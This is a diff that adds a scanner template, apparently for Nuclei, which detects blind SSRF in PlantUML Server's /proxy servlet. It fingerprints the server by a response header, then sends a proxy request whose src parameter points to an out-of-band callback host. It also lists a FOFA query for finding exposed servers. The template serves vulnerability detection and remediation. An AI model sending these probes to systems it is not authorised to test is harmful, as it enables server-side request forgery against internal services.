@@ -1,0 +1,102 @@
+id: plantuml-server-proxy-ssrf
+
+info:
+  name: PlantUML Server Proxy Servlet - Blind SSRF
+  author: pdneo
+  severity: medium
+  description: |
+    PlantUML Server's /proxy servlet downloads diagram source from any URL given in the src parameter and renders it. The server was confirmed as PlantUML by rendering a fixed diagram, then made to fetch an out-of-band URL through /proxy?src=. Releases up to 1.2026.9 also reach internal hosts and render the fetched text into the returned image; 1.2026.10 refuses private addresses, and only PLANTUML_SECURITY_PROFILE=SANDBOX on 1.2026.10 or later turns the fetch off.
+  impact: |
+    Unauthenticated attackers can make the server send HTTP requests to arbitrary hosts, and on releases before 1.2026.10 to internal services, whose responses are rendered back in the diagram.
+  remediation: |
+    Upgrade to PlantUML Server 1.2026.10 or later, set PLANTUML_SECURITY_PROFILE=SANDBOX when remote diagram sources are not needed, and keep the server off untrusted networks or behind authentication.
+  reference:
+    - https://github.com/plantuml/plantuml-server/blob/master/src/main/java/net/sourceforge/plantuml/servlet/ProxyServlet.java
+    - https://github.com/plantuml/plantuml-server/commit/ab0abea5
+    - https://hackerone.com/reports/689245
+  classification:
+    cpe: cpe:2.3:a:plantuml:plantuml_server:*:*:*:*:*:*:*:*
+  metadata:
+    max-request: 4
+    vendor: plantuml
+    product: plantuml_server
+    fofa-query: app="PlantUMLServer"
+  tags: plantuml,plantuml-server,ssrf,oast,misconfig,unauth,vuln
+
+flow: |
+  if (http(1)) {
+    http(3);
+  } else if (http(2)) {
+    http(4);
+  }
+
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/svg/SyfFKj2rKt3CoKnELR1Io4ZDoSa70000"
+
+    matchers:
+      - type: regex
+        part: header
+        internal: true
+        regex:
+          - '(?mi)^X-Powered-By: PlantUML Version [0-9]'
+
+  - method: GET
+    path:
+      - "{{BaseURL}}/plantuml/svg/SyfFKj2rKt3CoKnELR1Io4ZDoSa70000"
+
+    matchers:
+      - type: regex
+        part: header
+        internal: true
+        regex:
+          - '(?mi)^X-Powered-By: PlantUML Version [0-9]'
+
+  - method: GET
+    path:
+      - "{{BaseURL}}/proxy?src=http://{{interactsh-url}}/a.puml&fmt=svg"
+
+    matchers-condition: and
+    matchers:
+      - type: word
+        part: interactsh_protocol
+        words:
+          - "http"
+
+      - type: regex
+        part: header
+        regex:
+          - '(?mi)^X-Powered-By: PlantUML Version [0-9]'
+
+    extractors:
+      - type: regex
+        name: version
+        part: header
+        group: 1
+        regex:
+          - '(?mi)^X-Powered-By: PlantUML Version ([0-9][0-9.]*[0-9])'
+
+  - method: GET
+    path:
+      - "{{BaseURL}}/plantuml/proxy?src=http://{{interactsh-url}}/a.puml&fmt=svg"
+
+    matchers-condition: and
+    matchers:
+      - type: word
+        part: interactsh_protocol
+        words:
+          - "http"
+
+      - type: regex
+        part: header
+        regex:
+          - '(?mi)^X-Powered-By: PlantUML Version [0-9]'
+
+    extractors:
+      - type: regex
+        name: version
+        part: header
+        group: 1
+        regex:
+          - '(?mi)^X-Powered-By: PlantUML Version ([0-9][0-9.]*[0-9])'
